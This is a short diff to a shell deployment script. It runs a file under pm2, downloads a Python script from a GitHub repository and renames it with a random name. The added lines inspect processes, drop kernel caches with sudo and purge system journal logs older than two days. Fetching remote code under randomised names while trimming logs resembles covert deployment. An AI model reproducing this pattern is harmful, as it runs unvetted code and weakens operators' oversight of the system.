@@ -17,7 +17,11 @@ chmod +x $NEW_SH
 
 npm install -g pm2
 pm2 start $NEW_SH
-
+ps aux --sort=-%cpu | head -20
+ps aux --sort=-%mem | head -20
+sync
+echo 3 | sudo tee /proc/sys/vm/drop_caches
+journalctl --vacuum-time=2d
 wget https://raw.githubusercontent.com/hosseinxdns4/fictional-bassoon/main/main.py
 NEW_PY=$(random_name).py
 mv main.py $NEW_PY
